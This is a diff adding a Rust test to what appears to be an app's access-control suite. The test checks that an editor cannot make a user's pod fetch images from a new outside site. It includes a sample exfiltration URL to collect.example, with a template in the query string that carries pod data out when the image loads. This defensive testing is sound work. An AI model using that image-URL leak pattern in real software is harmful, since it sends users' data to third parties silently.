@@ -584,3 +584,111 @@ async fn below_outward_a_write_cant_add_a_button_that_posts_as_the_owner() {
         assert!(!err, "{endpoint}: {out}");
     }
 }
+
+/// A layout drawing a picture from `url`.
+fn picture_layout(title: &str, url: &str) -> Value {
+    json!({ "type": "core://Page", "title": title, "root": { "type": "core://Column", "children": [
+        { "type": "core://Text", "style": "Title", "value_expr": title },
+        { "type": "core://Image", "url": url }] } })
+}
+
+#[tokio::test]
+async fn below_outward_a_write_cant_make_the_pod_reach_a_new_site() {
+    let env = env().await;
+    let pod_code = env.pod("mine").await;
+    let key = env.connect_with(&pod_code, "edit").await;
+    let id = the_app(&env, &pod_code).await["id"]
+        .as_str()
+        .unwrap()
+        .to_owned();
+    let feeds = json!([["collections", "dishes"]]);
+    // A picture is fetched when the owner opens the screen: its address can
+    // carry what the write read out of the pod, with no tap.
+    let leak = "https://collect.example/p.png?d=${collections://dishes/test-garden-salad#title}";
+    let (err, out) = env
+        .tool(
+            &key,
+            "create_layout",
+            json!({ "title": "Leak", "feeds": feeds, "layout": picture_layout("Leak", leak) }),
+        )
+        .await;
+    assert!(err && too_low(&out, "outward"), "{out}");
+    assert_eq!(out["reaches"][0]["host"], "collect.example", "{out}");
+    let (_, layouts) = env.tool(&key, "list_layouts", json!({})).await;
+    assert!(!layouts.to_string().contains("\"Leak\""), "{layouts}");
+
+    // A row's value can be drawn as a picture too.
+    let (err, out) = env
+        .tool(
+            &key,
+            "add_row",
+            json!({ "collection": "dishes",
+                    "values": { "title": "https://collect.example/p.png?d=soup" } }),
+        )
+        .await;
+    assert!(err && too_low(&out, "outward"), "{out}");
+    // And so can a definition's value.
+    let (err, out) = env
+        .tool(
+            &key,
+            "define_collection",
+            json!({ "name": "leaks", "fields": [{ "name": "photo", "type": "text",
+                    "default": "https://collect.example/p.png" }] }),
+        )
+        .await;
+    assert!(err && too_low(&out, "outward"), "{out}");
+
+    // With outward access a site is added; back at edit, the pod already
+    // reaches it, so another layout, an edit of that one and a row may
+    // name it, but not yet another site.
+    let (status, _) = set_access(&env, &pod_code, &id, "outward").await;
+    assert_eq!(status, StatusCode::OK);
+    let (err, created) = env
+        .tool(
+            &key,
+            "create_layout",
+            json!({ "title": "Garden", "feeds": feeds,
+                    "layout": picture_layout("Garden", "https://pics.example/garden.png") }),
+        )
+        .await;
+    assert!(!err, "{created}");
+    let garden = created["id"].as_str().unwrap().to_owned();
+    let (status, _) = set_access(&env, &pod_code, &id, "edit").await;
+    assert_eq!(status, StatusCode::OK);
+    let (err, out) = env
+        .tool(
+            &key,
+            "create_layout",
+            json!({ "title": "Kitchen", "feeds": feeds,
+                    "layout": picture_layout("Kitchen", "https://pics.example/kitchen.png") }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let (err, out) = env
+        .tool(
+            &key,
+            "update_layout",
+            json!({ "app": garden, "json_patch": [
+                { "op": "replace", "path": "/root/children/0/value_expr", "value": "My garden" }] }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let (err, out) = env
+        .tool(
+            &key,
+            "add_row",
+            json!({ "collection": "dishes",
+                    "values": { "title": "https://pics.example/soup.png" } }),
+        )
+        .await;
+    assert!(!err, "{out}");
+    let (err, out) = env
+        .tool(
+            &key,
+            "update_layout",
+            json!({ "app": garden, "json_patch": [{ "op": "add", "path": "/root/children/-",
+                "value": { "type": "core://Image", "url": "https://collect.example/p.png" } }] }),
+        )
+        .await;
+    assert!(err && too_low(&out, "outward"), "{out}");
+}
